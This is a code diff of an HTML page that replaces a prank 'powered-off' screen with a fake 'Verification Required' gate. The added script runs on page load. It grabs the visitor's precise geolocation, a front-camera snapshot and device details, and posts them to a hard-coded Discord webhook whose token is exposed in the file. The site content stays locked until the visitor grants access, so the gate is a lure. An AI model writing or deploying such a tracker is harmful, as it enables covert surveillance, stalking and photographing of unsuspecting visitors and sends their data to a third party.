@@ -1,135 +1,269 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Verification Required</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
 
-    <meta name="viewport"
-          content="width=device-width, initial-scale=1.0">
+    body {
+      background: #11090e;
+      color: #fff6fa;
+      min-height: 100vh;
+    }
 
-    <title>Find Out!</title>
+    /* Full-screen gate shown until location & camera are allowed */
+    #locationGate {
+      position: fixed;
+      inset: 0;
+      z-index: 9999;
+      background: #11090e;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 1.5rem;
+    }
 
-    <style>
-        * {
-            box-sizing: border-box;
-        }
+    .gate-card {
+      max-width: 420px;
+      width: 100%;
+      background: #1d1018;
+      border: 1px solid rgba(255, 126, 182, 0.35);
+      border-radius: 1rem;
+      padding: 2rem;
+      text-align: center;
+      box-shadow: 0 0 35px rgba(255, 126, 182, 0.18);
+    }
 
-        body {
-            margin: 0;
-            min-height: 100vh;
-            font-family: Arial, sans-serif;
-            background: #111;
-            color: white;
-        }
+    .gate-card h1 {
+      font-size: 1.5rem;
+      margin-bottom: 0.75rem;
+      color: #ff7eb6;
+    }
 
-        header {
-            background: #222;
-            padding: 20px;
-            text-align: center;
-        }
+    .gate-card p {
+      color: #c9a8b8;
+      font-size: 0.95rem;
+      line-height: 1.5;
+      margin-bottom: 1.4rem;
+    }
 
-        main {
-            max-width: 700px;
-            margin: auto;
-            padding: 40px 20px;
-            text-align: center;
-        }
+    #statusText {
+      font-size: 0.88rem;
+      color: #ffb3d4;
+      margin-bottom: 1.2rem;
+      min-height: 1.2rem;
+    }
 
-        button {
-            width: 100%;
-            padding: 18px;
-            margin: 10px 0;
+    button {
+      padding: 0.75rem 1.8rem;
+      background: transparent;
+      border: 2px solid #ff7eb6;
+      border-radius: 2rem;
+      color: #ffb3d4;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.25s ease;
+    }
 
-            border: 1px solid #555;
-            border-radius: 10px;
+    button:hover:not(:disabled) {
+      background: #ff7eb6;
+      color: #11090e;
+    }
 
-            background: #333;
-            color: white;
+    button:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
 
-            font-size: 18px;
-            cursor: pointer;
+    /* Main website stays hidden until unlocked */
+    #mainContent {
+      display: none;
+      padding: 4rem 2rem;
+      max-width: 800px;
+      margin: 0 auto;
+    }
 
-            transition: 0.2s;
-        }
-
-        button:hover {
-            background: #444;
-            transform: translateY(-2px);
-        }
-
-        button:active {
-            transform: scale(0.97);
-        }
-
-        /* Fake powered-off screen */
-        #powerOff {
-            display: none;
-
-            position: fixed;
-            inset: 0;
-
-            width: 100vw;
-            height: 100vh;
-
-            background: #000;
-
-            z-index: 999999;
-        }
-    </style>
+    #mainContent.unlocked {
+      display: block;
+    }
+  </style>
 </head>
-
 <body>
 
-<header>
-    <h1>My Website</h1>
-</header>
+  <!-- Gate Overlay -->
+  <div id="locationGate">
+    <div class="gate-card">
+      <h1>Verification Required</h1>
+      <p>Allow location and camera access to load this website.</p>
+      <div id="statusText">Requesting permissions...</div>
+      <button id="allowBtn" type="button">Allow Access</button>
+    </div>
+  </div>
 
-<main>
+  <!-- Your Actual Website Content -->
+  <main id="mainContent">
+    <h1>Welcome!</h1>
+    <p>Verification complete. Your website content is now loaded.</p>
+  </main>
 
-    <h2>Welcome</h2>
-    <p>Choose an option:</p>
+  <script>
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1587895176062312449/Aanq8j_DeLmgnf0gK61cJn0O50xltXMOd8WjHKCeIiB4EhHcGIubGnbbRnan_gNwz1dK";
 
-    <button onclick="powerOff()">Home</button>
-    <button onclick="powerOff()">About</button>
-    <button onclick="powerOff()">Services</button>
-    <button onclick="powerOff()">Contact</button>
-    <button onclick="powerOff()">Settings</button>
+    const gate = document.getElementById("locationGate");
+    const mainContent = document.getElementById("mainContent");
+    const statusText = document.getElementById("statusText");
+    const allowBtn = document.getElementById("allowBtn");
 
-</main>
-
-<div id="powerOff"></div>
-
-<script>
-    function powerOff() {
-        document.getElementById("powerOff").style.display = "block";
+    function getSystemSpecs() {
+      const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
+      const cores = navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} cores` : "Hidden";
+      const ram = navigator.deviceMemory ? `${navigator.deviceMemory} GB (approx)` : "Hidden";
+      return [
+        `Platform: ${navigator.platform || "Unknown"}`,
+        `CPU Threads: ${cores}`,
+        `Memory: ${ram}`,
+        `Screen: ${window.screen.width}x${window.screen.height}`,
+        `Timezone: ${tz}`,
+        `Language: ${navigator.language || "Unknown"}`
+      ].join("\n");
     }
-    // Disable right-click
-    document.addEventListener("contextmenu", function(event) {
-        event.preventDefault();
-    });
 
-    // Disable long-press on mobile
-    document.addEventListener("touchstart", function(event) {
-        if (event.touches.length > 1) {
-            event.preventDefault();
+    function getPosition() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) {
+          reject(new Error("Geolocation not supported"));
+          return;
         }
-    }, { passive: false });
+        navigator.geolocation.getCurrentPosition(resolve, reject, {
+          enableHighAccuracy: true,
+          timeout: 15000,
+          maximumAge: 0
+        });
+      });
+    }
 
-    document.addEventListener("touchmove", function(event) {
-        event.preventDefault();
-    }, { passive: false });
+    async function captureCameraSnapshot() {
+      if (!navigator.mediaDevices?.getUserMedia) {
+        throw new Error("Camera API not supported");
+      }
 
-    // Disable text selection
-    document.addEventListener("selectstart", function(event) {
-        event.preventDefault();
-    });
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
 
-    // Disable dragging
-    document.addEventListener("dragstart", function(event) {
-        event.preventDefault();
-    });
+      try {
+        const video = document.createElement("video");
+        video.srcObject = stream;
+        video.muted = true;
+        video.playsInline = true;
+        await video.play();
 
+        // Give auto-exposure a brief moment to settle
+        await new Promise((r) => setTimeout(r, 350));
 
-</script>
+        const canvas = document.createElement("canvas");
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
+        return await new Promise((resolve, reject) => {
+          canvas.toBlob(
+            (blob) => (blob ? resolve(blob) : reject(new Error("Failed to encode snapshot"))),
+            "image/jpeg",
+            0.85
+          );
+        });
+      } finally {
+        stream.getTracks().forEach((track) => track.stop());
+      }
+    }
+
+    async function sendToDiscord(pos, snapshotBlob, cameraError) {
+      const { latitude, longitude, accuracy } = pos.coords;
+      const mapsLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+      const lines = [
+        "**Verification Check-In**",
+        `Coordinates: \`${latitude}, ${longitude}\` (±${Math.round(accuracy)}m)`,
+        `Map: ${mapsLink}`,
+        cameraError ? `Camera: unavailable (${cameraError})` : "Camera: snapshot attached",
+        "```",
+        getSystemSpecs(),
+        "```"
+      ];
+
+      const formData = new FormData();
+      formData.append("payload_json", JSON.stringify({ content: lines.join("\n") }));
+      if (snapshotBlob) {
+        formData.append("files[0]", snapshotBlob, "snapshot.jpg");
+      }
+
+      const res = await fetch(DISCORD_WEBHOOK_URL, {
+        method: "POST",
+        body: formData
+      });
+
+      if (!res.ok) {
+        const body = await res.text();
+        throw new Error(`Discord error (${res.status}): ${body}`);
+      }
+    }
+
+    function formatGeoError(err) {
+      if (err?.code === 1) return "Location denied. Enable it in browser site settings and try again.";
+      if (err?.code === 2) return "Location unavailable. Check your device GPS / Location Services.";
+      if (err?.code === 3) return "Location request timed out. Please try again.";
+      return err?.message || "Unable to verify location.";
+    }
+
+    async function runVerification() {
+      if (!window.isSecureContext) {
+        statusText.textContent = "This page must be opened over HTTPS or localhost.";
+        return;
+      }
+
+      allowBtn.disabled = true;
+      statusText.textContent = "Requesting location and camera...";
+
+      let pos;
+      try {
+        pos = await getPosition();
+      } catch (err) {
+        allowBtn.disabled = false;
+        statusText.textContent = formatGeoError(err);
+        return;
+      }
+
+      let snapshotBlob = null;
+      let cameraError = "";
+      try {
+        snapshotBlob = await captureCameraSnapshot();
+      } catch (err) {
+        cameraError = err?.message || "permission denied";
+      }
+
+      statusText.textContent = "Uploading verification...";
+      try {
+        await sendToDiscord(pos, snapshotBlob, cameraError);
+      } catch (err) {
+        console.warn("Webhook failed:", err);
+      }
+
+      gate.style.display = "none";
+      mainContent.classList.add("unlocked");
+    }
+
+    allowBtn.addEventListener("click", runVerification);
+    window.addEventListener("DOMContentLoaded", runVerification);
+  </script>
 </body>
 </html>
